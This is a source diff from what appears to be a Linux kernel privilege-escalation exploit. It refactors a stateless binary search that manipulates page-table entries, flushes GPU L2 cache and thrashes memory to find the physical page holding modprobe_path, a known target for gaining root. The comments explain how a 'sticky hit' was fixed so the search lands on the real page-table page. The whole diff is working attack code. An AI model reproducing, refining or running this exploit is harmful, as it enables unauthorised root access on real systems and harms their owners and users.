@@ -1657,48 +1657,74 @@ static uint32_t write_entry2_subset(int lo, int hi, uint64_t target)
  * Writes entry1 <- PTE(0x3581000) on [lo,mid) and checks whether the chunk's
  * page at +0x1000+0x8ac now reads "/sbi" (modprobe_path at phys 0x35818ac). */
 static void log_sync(void);
-static int try_bsearch_live_page(uint32_t chunk, uint32_t search_lo, uint32_t search_hi,
-                                 uint32_t *out_page)
+
+static uint64_t read_chunk_qword(uint32_t chunk, uint32_t off)
 {
     char rb[128];
-    uint32_t lo = search_lo, hi = search_hi;
-    while (hi - lo > 1) {
-        uint32_t mid = lo + (hi - lo) / 2;
-        write_entry2_subset((int)lo, (int)mid, 0x3581000ull);
-        gpu_l2_evict_small();
-        if (thrash_chunk0()) return 0;
-        if (send_thrash()) return 0;
-        child_evict();
-        unsigned long long sv = 0;
-        fprintf(cin, "R %u %x 8\n", chunk, 0x1000u + 0x8acu);
-        if (crecv(rb, sizeof rb) && rb[0] == 'D') {
-            for (int k = 0; k < 8; k++) {
-                unsigned v = 0; sscanf(rb + 2 + k * 2, "%2x", &v);
-                sv |= ((unsigned long long)v) << (8 * k);
-            }
-        }
-        int hit = ((uint32_t)sv == 0x6962732fu); /* "/sbi" */
-        if (hit) hi = mid;
-        else lo = mid;
-    }
-    write_entry2_subset((int)lo, (int)lo + 1, 0x3581000ull);
-    gpu_l2_evict_small();
-    thrash_chunk0();
-    send_thrash();
-    child_evict();
     unsigned long long sv = 0;
-    fprintf(cin, "R %u %x 8\n", chunk, 0x1000u + 0x8acu);
+    fprintf(cin, "R %u %x 8\n", chunk, off);
     if (crecv(rb, sizeof rb) && rb[0] == 'D') {
         for (int k = 0; k < 8; k++) {
             unsigned v = 0; sscanf(rb + 2 + k * 2, "%2x", &v);
             sv |= ((unsigned long long)v) << (8 * k);
         }
     }
-    printf("[*] bsearch candidate chunk=%u range=[%u,%u) p=%u v=%llx %s\n",
-           chunk, search_lo, search_hi, lo, (unsigned long long)sv,
-           ((uint32_t)sv == 0x6962732fu) ? "MATCH" : "miss");
+    return sv;
+}
+
+static void flush_pt_window(void)
+{
+    gpu_l2_evict_small();
+    thrash_chunk0();
+    send_thrash();
+    child_evict();
+}
+
+/* Stateless binary search for a candidate chunk's PTE page among stale pages
+ * [search_lo, search_hi).  On EVERY step, reset the whole remaining range
+ * [lo,hi) to reference page B (pa_b) BEFORE writing candidate subrange [lo,mid)
+ * to page A (modprobe_path page 0x3581000, whose +0x8ac holds "/sbin/mo").
+ * Without resetting pa_b, a hit page written in an earlier step keeps pointing
+ * at page A forever ("sticky hit") and bsearch wrongly converges to the left
+ * boundary lo (3584/3840) rather than the real PTE page. */
+static int try_bsearch_live_page(uint32_t chunk, uint32_t search_lo, uint32_t search_hi,
+                                 uint32_t *out_page)
+{
+    const uint64_t pa_a = 0x3581000ull;
+    uint64_t pa_b = 0x3582000ull;
+
+    write_entry2_subset((int)search_lo, (int)search_hi, pa_b);
+    flush_pt_window();
+    unsigned long long vB = read_chunk_qword(chunk, 0x1000u + 0x8acu);
+    if ((uint32_t)vB == 0x6962732fu) {
+        pa_b = 0x3583000ull;
+        write_entry2_subset((int)search_lo, (int)search_hi, pa_b);
+        flush_pt_window();
+        vB = read_chunk_qword(chunk, 0x1000u + 0x8acu);
+    }
+
+    uint32_t lo = search_lo, hi = search_hi;
+    int steps = 0;
+    while (hi - lo > 1) {
+        uint32_t mid = lo + (hi - lo) / 2;
+        write_entry2_subset((int)lo, (int)hi, pa_b);     /* full reset -> no stickiness */
+        write_entry2_subset((int)lo, (int)mid, pa_a);   /* candidate half -> page A */
+        flush_pt_window();
+        unsigned long long sv = read_chunk_qword(chunk, 0x1000u + 0x8acu);
+        int hit = ((uint32_t)sv == 0x6962732fu);
+        if (hit) hi = mid; else lo = mid;
+        steps++;
+    }
+    /* Final decisive verify: reset ENTIRE range to pa_b, write ONLY page lo to pa_a. */
+    write_entry2_subset((int)search_lo, (int)search_hi, pa_b);
+    write_entry2_subset((int)lo, (int)lo + 1, pa_a);
+    flush_pt_window();
+    unsigned long long sv = read_chunk_qword(chunk, 0x1000u + 0x8acu);
+    int ok = ((uint32_t)sv == 0x6962732fu);
+    printf("[*] bsearch chunk=%u range=[%u,%u) steps=%d final p=%u v=%llx %s\n",
+           chunk, search_lo, search_hi, steps, lo, sv, ok ? "MATCH" : "miss");
     log_sync();
-    if ((uint32_t)sv == 0x6962732fu) { *out_page = lo; return 1; }
+    if (ok) { *out_page = lo; return 1; }
     return 0;
 }
 
